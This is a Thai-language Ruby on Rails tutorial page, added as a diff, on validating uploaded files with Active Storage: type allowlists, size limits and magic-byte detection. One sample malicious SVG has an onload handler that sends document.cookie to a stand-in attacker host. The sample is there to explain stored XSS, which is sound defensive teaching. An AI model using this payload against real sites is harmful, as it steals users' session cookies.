@@ -1,0 +1,143 @@
+<!DOCTYPE html>
+<html lang="th" data-lang="rails">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>ตรวจสอบไฟล์ที่อัปโหลด · Rails Guide | SaKKo</title>
+<!-- seo:start -->
+<meta name="description" content="การรับไฟล์อะไรก็ได้จากอินเทอร์เน็ตคือวิธีที่เร็วที่สุดในการทำให้ disk เต็มหรือเปิดช่องโหว่ XSS ดังนั้นต้องตรวจสอบทั้ง content type และขนาดไฟล์บน model เสมอ">
+<meta name="keywords" content="active, storage, validation, content, type, size, byte_size, ruby on rails, rails api">
+<meta name="author" content="Tanasak Tantitarntong (SaKKo)">
+<meta name="robots" content="index, follow, max-image-preview:large, max-snippet:-1">
+<link rel="canonical" href="https://www.sakko.dev/th/r130-file-validation.html">
+<link rel="alternate" hreflang="en" href="https://www.sakko.dev/r130-file-validation.html">
+<link rel="alternate" hreflang="th" href="https://www.sakko.dev/th/r130-file-validation.html">
+<link rel="alternate" hreflang="x-default" href="https://www.sakko.dev/r130-file-validation.html">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="คู่มือนักพัฒนา · SaKKo">
+<meta property="og:title" content="ตรวจสอบไฟล์ที่อัปโหลด · Rails Guide | SaKKo">
+<meta property="og:description" content="การรับไฟล์อะไรก็ได้จากอินเทอร์เน็ตคือวิธีที่เร็วที่สุดในการทำให้ disk เต็มหรือเปิดช่องโหว่ XSS ดังนั้นต้องตรวจสอบทั้ง content type และขนาดไฟล์บน model เสมอ">
+<meta property="og:url" content="https://www.sakko.dev/th/r130-file-validation.html">
+<meta property="og:locale" content="th_TH">
+<meta property="og:locale:alternate" content="en_US">
+<meta property="og:image" content="https://www.sakko.dev/assets/og-card.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="ตรวจสอบไฟล์ที่อัปโหลด · Rails Guide | SaKKo">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="ตรวจสอบไฟล์ที่อัปโหลด · Rails Guide | SaKKo">
+<meta name="twitter:description" content="การรับไฟล์อะไรก็ได้จากอินเทอร์เน็ตคือวิธีที่เร็วที่สุดในการทำให้ disk เต็มหรือเปิดช่องโหว่ XSS ดังนั้นต้องตรวจสอบทั้ง content type และขนาดไฟล์บน model เสมอ">
+<meta name="twitter:image" content="https://www.sakko.dev/assets/og-card.png">
+<script type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":["TechArticle","LearningResource"],"headline":"ตรวจสอบไฟล์ที่อัปโหลด","name":"ตรวจสอบไฟล์ที่อัปโหลด · Rails Guide | SaKKo","description":"การรับไฟล์อะไรก็ได้จากอินเทอร์เน็ตคือวิธีที่เร็วที่สุดในการทำให้ disk เต็มหรือเปิดช่องโหว่ XSS ดังนั้นต้องตรวจสอบทั้ง content type และขนาดไฟล์บน model เสมอ","url":"https://www.sakko.dev/th/r130-file-validation.html","mainEntityOfPage":"https://www.sakko.dev/th/r130-file-validation.html","inLanguage":"th","image":"https://www.sakko.dev/assets/og-card.png","isAccessibleForFree":true,"author":{"@type":"Person","name":"Tanasak Tantitarntong","alternateName":"SaKKo","url":"https://www.sakko.dev/about.html","sameAs":["https://www.youtube.com/sakkosama","https://www.sakko.dev"]},"publisher":{"@type":"Person","name":"Tanasak Tantitarntong","alternateName":"SaKKo","url":"https://www.sakko.dev/about.html","sameAs":["https://www.youtube.com/sakkosama","https://www.sakko.dev"]},"isPartOf":{"@type":"WebSite","name":"คู่มือนักพัฒนา · SaKKo","url":"https://www.sakko.dev/th/"}},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"หน้าแรก","item":"https://www.sakko.dev/th/"},{"@type":"ListItem","position":2,"name":"Track #3 · คู่มือ Ruby on Rails API","item":"https://www.sakko.dev/th/r001-why-rails.html"},{"@type":"ListItem","position":3,"name":"ตรวจสอบไฟล์ที่อัปโหลด","item":"https://www.sakko.dev/th/r130-file-validation.html"}]}]}</script>
+<!-- seo:end -->
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Chakra+Petch:wght@400;600&display=swap" rel="stylesheet">
+
+<link rel="icon" href="../favicon.ico" sizes="32x32">
+<link rel="icon" href="../favicon.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="../apple-touch-icon.png">
+<link rel="manifest" href="../site.webmanifest">
+<meta name="theme-color" content="#f6f5f1">
+<link rel="stylesheet" href="../assets/site.css?v=9e0b4112e4">
+<script src="../assets/consent.js?v=037bb4728c"></script>
+</head>
+<body data-slug="r130-file-validation">
+<div class="win">
+  <header class="hdr"><div class="titlebar"><span class="dots"><i></i><i></i><i></i></span><span class="t">guest@websec: ~/websec/r130-file-validation/th — zsh — 100×40</span>
+    <a class="by" href="about.html" title="เกี่ยวกับผู้เขียน"><span class="w0">เขียนโดย </span>SaKKo</a>
+    <a class="yt" href="https://www.youtube.com/sakkosama" target="_blank" rel="noopener" title="ช่อง YouTube ของ SaKKo"><svg viewBox="0 0 28 20" aria-hidden="true"><rect width="28" height="20" rx="5" fill="#f00"/><path d="M11 5.5v9l8-4.5z" fill="#fff"/></svg><span>YouTube</span></a>
+    <span class="lsw" role="group" aria-label="ภาษา"><a href="../r130-file-validation.html" data-setlang="en">EN</a><a href="r130-file-validation.html" aria-current="true" data-setlang="th">TH</a></span></div>
+  <nav class="top" aria-label="บทเรียน"><a href="index.html#rails" title="หน้าแรก">~/</a>
+<a class="trk" href="index.html#security">#1 ความปลอดภัย</a>
+<a class="trk" href="s01-ubuntu-server-setup.html">#2 server</a>
+<a class="trk on" href="r001-why-rails.html">#3 rails</a>
+<a class="trk" href="t01-touch-typing.html">#4 typing</a>
+<span class="grp">| ส่วนที่ 17 · อัปโหลดไฟล์และรูปภาพ:</span>
+<a href="r126-activestorage-setup.html" title="ติดตั้ง Active Storage">r126·activestorage-setup</a>
+<a href="r127-upload-image-api.html" title="API อัปโหลดรูปภาพ">r127·upload-image-api</a>
+<a href="r128-multipart.html" title="multipart/form-data">r128·multipart-form-data</a>
+<a href="r129-image-variants.html" title="ย่อรูปภาพด้วย variants">r129·image-variants</a>
+<a href="r130-file-validation.html" aria-current="page" title="ตรวจสอบไฟล์ที่อัปโหลด">r130·file-validation</a>
+<a href="r131-storage-config.html" title="การตั้งค่า Storage Service">r131·storage-config</a>
+<a href="index.html#rails" title="บทเรียน Rails ทั้งหมด">ทุกบทเรียน ↗</a></nav></header>
+  <main>
+<div class="col">
+<p class="prompt">guest@websec ~ % <b>man r130-file-validation</b></p>
+<h1>ตรวจสอบไฟล์ที่อัปโหลด</h1>
+<p class="lede">การรับไฟล์อะไรก็ได้จากอินเทอร์เน็ตคือวิธีที่เร็วที่สุดในการทำให้ disk เต็มหรือเปิดช่องโหว่ XSS ดังนั้นต้องตรวจสอบทั้ง content type และขนาดไฟล์บน model เสมอ</p>
+<div class="tldr">ทำ allowlist เฉพาะ MIME type ที่ปลอดภัย (เช่น <code>image/png</code>, <code>image/jpeg</code>, <code>image/webp</code>) และจำกัด <code>byte_size</code> ห้ามเชื่อชื่อไฟล์หรือ header <code>Content-Type</code> จาก client และห้ามเสิร์ฟไฟล์ SVG ที่ผู้ใช้อัปโหลดแบบ inline</div>
+
+<h2 class="h-how">เขียน custom validation บน model</h2>
+<p>Active Storage ไม่ได้ตรวจชนิดหรือขนาดไฟล์ให้เราโดยอัตโนมัติ ให้เขียน custom validation method บน model เพื่อให้การอัปโหลดที่ไม่ผ่านเกณฑ์ล้มเหลวด้วย <code>422 Unprocessable Content</code> ก่อนที่จะบันทึกอะไรลงไป:</p>
+<div class="code" data-label="ruby · app/models/user.rb"><pre>class User &lt; ApplicationRecord
+  ALLOWED_AVATAR_TYPES = %w[image/jpeg image/png image/webp].freeze
+  MAX_AVATAR_SIZE = 5.megabytes
+
+  has_one_attached :avatar
+
+  validate :acceptable_avatar
+
+  private
+
+  def acceptable_avatar
+    return unless avatar.attached?
+
+    unless avatar.content_type.in?(ALLOWED_AVATAR_TYPES)
+      errors.add(:avatar, "must be a JPEG, PNG, or WebP image")
+    end
+
+    if avatar.byte_size &gt; MAX_AVATAR_SIZE
+      errors.add(:avatar, "must be smaller than 5 MB")
+    end
+  end
+end</pre></div>
+<p>อย่าลืมใส่ <code>return unless avatar.attached?</code> เสมอ เพื่อให้ผู้ใช้ที่ยังไม่มี avatar (หรือการอัปเดตที่ไม่แตะต้อง avatar) ยังบันทึกได้ตามปกติ</p>
+
+<h2 class="h-style">หรือใช้ active_storage_validations</h2>
+<p>ถ้ามีหลาย model ที่รับไฟล์อัปโหลด gem <code>active_storage_validations</code> จะช่วยลดโค้ดซ้ำซ้อนด้วย validation แบบประกาศชัดเจน:</p>
+<div class="code" data-label="ruby · app/models/user.rb"><pre>class User &lt; ApplicationRecord
+  has_one_attached :avatar
+
+  validates :avatar,
+    content_type: %w[image/jpeg image/png image/webp],
+    size: { less_than: 5.megabytes, message: "must be smaller than 5 MB" }
+end</pre></div>
+
+<h2 class="h-danger">ห้ามเชื่อชื่อไฟล์หรือ Content-Type จาก client</h2>
+<p>ผู้โจมตีสามารถเปลี่ยนชื่อ <code>evil.html</code> เป็น <code>avatar.png</code> แล้วส่ง <code>Content-Type: image/png</code> มาใน <code>curl</code> request ได้ การเช็ก <code>filename.end_with?(".png")</code> หรือดู HTTP header ดิบจึงไม่มีประโยชน์</p>
+<p>เมื่อ Active Storage สร้าง blob มันจะใช้ gem <b>Marcel</b> ตรวจสอบ <b>magic bytes</b> ของไฟล์ (byte แรกๆ ของไฟล์ที่ระบุรูปแบบจริงของมัน — เช่น ไฟล์ PNG ทุกไฟล์จะขึ้นต้นด้วย <code>89 50 4E 47</code>) แล้วตั้งค่า <code>blob.content_type</code> จากการตรวจสอบนั้น การเช็ก <code>avatar.content_type</code> เทียบกับ allowlist จึงเป็นการตรวจชนิดไฟล์จริง ไม่ใช่แค่คำอ้างของ client</p>
+<p>หากต้องการเจาะลึกเรื่องการโจมตีผ่านการอัปโหลดไฟล์, path traversal และ download header ที่ปลอดภัย อ่านต่อได้ที่ <a href="10-redirection-and-files.html">บทเรียนความปลอดภัยที่ 10: Redirection และไฟล์</a></p>
+
+<h2 class="h-danger">ทำไม SVG ถึงอันตรายสำหรับการอัปโหลดของผู้ใช้</h2>
+<p>SVG ดูเหมือนรูปภาพ แต่จริงๆ แล้วมันคือเอกสาร XML ที่สามารถฝัง JavaScript ที่รันได้เอาไว้ข้างใน:</p>
+<div class="code" data-label="html · malicious.svg"><pre><span class="bad">&lt;svg xmlns="http://www.w3.org/2000/svg" onload="fetch('https://attacker.example/?c='+document.cookie)"&gt;
+  &lt;circle r="40" cx="50" cy="50" fill="red"/&gt;
+&lt;/svg&gt;</span></pre></div>
+<p>ถ้าเบราว์เซอร์เปิดไฟล์ SVG นั้นแบบ inline บนโดเมนของคุณ สคริปต์จะรันด้วยสิทธิ์ของ origin คุณ — กลายเป็น Stored XSS แบบคลาสสิก</p>
+<div class="warn"><b>ห้าม</b>ใส่ <code>image/svg+xml</code> ลงใน allowlist สำหรับไฟล์ที่ผู้ใช้อัปโหลด ให้ใช้เฉพาะรูปแบบ raster (<code>image/jpeg</code>, <code>image/png</code>, <code>image/webp</code>) และเพื่อการป้องกันชั้นที่สอง ค่าเริ่มต้นของ Rails <code>config.active_storage.content_types_to_serve_as_binary</code> จะบังคับให้ SVG และ HTML ดาวน์โหลดเป็น attachment แทนที่จะแสดงผลแบบ inline — ห้ามลบ <code>image/svg+xml</code> ออกจากรายการนั้น</div>
+
+<h2 class="h-fix">เช็กลิสต์ความปลอดภัยของการอัปโหลด</h2>
+<div class="sorter"><script type="application/json">{"buckets":[{"id":"safe","label":"แนวทางที่ปลอดภัย"},{"id":"risky","label":"เสี่ยง — ควรหลีกเลี่ยง"}],
+ "items":[
+  {"t":"ทำ allowlist เฉพาะ image/jpeg, image/png, image/webp และจำกัด byte_size","a":"safe","why":"จำกัดการอัปโหลดเฉพาะรูป raster และป้องกันไม่ให้ disk หรือ bandwidth เต็ม"},
+  {"t":"อนุญาต image/svg+xml สำหรับ avatar ของผู้ใช้","a":"risky","why":"SVG สามารถฝัง JavaScript และทำให้เกิด Stored XSS ได้หากแสดงผลแบบ inline"},
+  {"t":"ตรวจสอบไฟล์ด้วยการเช็ก filename.end_with?('.png')","a":"risky","why":"ผู้โจมตีเปลี่ยนชื่อไฟล์อะไรก็ได้ให้ลงท้ายด้วย .png ได้ ให้พึ่งพาการตรวจ magic bytes แทน"},
+  {"t":"เก็บ image/svg+xml ไว้ใน content_types_to_serve_as_binary","a":"safe","why":"บังคับให้เบราว์เซอร์ดาวน์โหลดไฟล์แทนที่จะรันสคริปต์ที่ฝังอยู่ข้างใน"}
+ ]}</script></div>
+
+<h2 class="h-try" id="check">ทดสอบความเข้าใจ</h2>
+<div class="quiz" data-a="2"><p>ทำไมการเช็ก <code>avatar.filename.to_s.end_with?(".jpg")</code> จึงไม่เพียงพอสำหรับการตรวจสอบไฟล์อัปโหลด?</p><div class="opts"><button type="button">Rails จะตัดนามสกุลไฟล์ออกก่อนบันทึก</button><button type="button">ไฟล์ JPEG สามารถลงท้ายด้วย <code>.png</code> ได้ด้วย</button><button type="button">Client สามารถเปลี่ยนชื่อไฟล์อันตรายใดๆ ให้ลงท้ายด้วย <code>.jpg</code> ได้</button></div><p class="explain">ชื่อไฟล์และ HTTP <code>Content-Type</code> header ถูกควบคุมโดย client ได้ Active Storage จึงตรวจ magic bytes ของไฟล์ด้วย Marcel เพื่อหาชนิดไฟล์จริง</p></div>
+
+<div class="quiz" data-a="0"><p>ทำไม avatar ที่ผู้ใช้อัปโหลดจึงไม่ควรอนุญาต <code>image/svg+xml</code>?</p><div class="opts"><button type="button">SVG เป็น XML ที่สามารถฝัง JavaScript ทำให้เกิดความเสี่ยง Stored XSS</button><button type="button">Active Storage ไม่สามารถเก็บไฟล์ SVG ได้</button><button type="button">ไฟล์ SVG มีขนาดใหญ่กว่า 5 MB เสมอ</button></div><p class="explain">SVG สามารถมีแท็ก <code>&lt;script&gt;</code> และ event handler อย่าง <code>onload</code> ได้ ให้ใช้เฉพาะรูป raster (JPEG, PNG, WebP) สำหรับไฟล์ที่ผู้ใช้อัปโหลด</p></div>
+
+<div class="quiz" data-a="1"><p>ใน custom validation ของ Active Storage จะเกิดอะไรขึ้นถ้าลืมเขียน <code>return unless avatar.attached?</code>?</p><div class="opts"><button type="button">Rails จะข้าม validation ให้อัตโนมัติ</button><button type="button">Record ที่ไม่มี avatar จะไม่ผ่าน validation หรือเกิด error ตอนเช็ก <code>content_type</code>/<code>byte_size</code></button><button type="button">Active Storage จะแนบรูปว่างเริ่มต้นให้เอง</button></div><p class="explain">เมื่อไม่มีไฟล์แนบ <code>avatar.content_type</code> และ <code>avatar.byte_size</code> จะเป็น <code>nil</code> ทำให้การตรวจสอบล้มเหลวหรือเกิด <code>NoMethodError</code></p></div>
+</div>
+
+<div class="col"><label class="readmark"><input type="checkbox" id="read-r130-file-validation"> ทำเครื่องหมายว่าอ่านบท r130 แล้ว</label><div class="pager"><a href="r129-image-variants.html">◀ r129 ย่อรูปภาพด้วย variants</a><a href="r131-storage-config.html">r131 การตั้งค่า Storage Service ▶</a></div></div>
+  </main>
+  <footer class="site">อ้างอิงจาก <a href="https://guides.rubyonrails.org/">Ruby on Rails Guides</a> (CC BY-SA 4.0) หนังสือ “เกิดอยากจะเขียน API ง่ายๆ ด้วย Ruby on Rails” และแนวทางการเขียนโค้ดในโปรเจกต์ของเรา ตัวอย่างโค้ดดัดแปลงเพื่อใช้สอน</footer>
+</div>
+<script src="../assets/site.js?v=3679aafbd8"></script>
+
+<script src="../assets/widgets.js?v=3fa516c92d"></script>
+</body>
+</html>
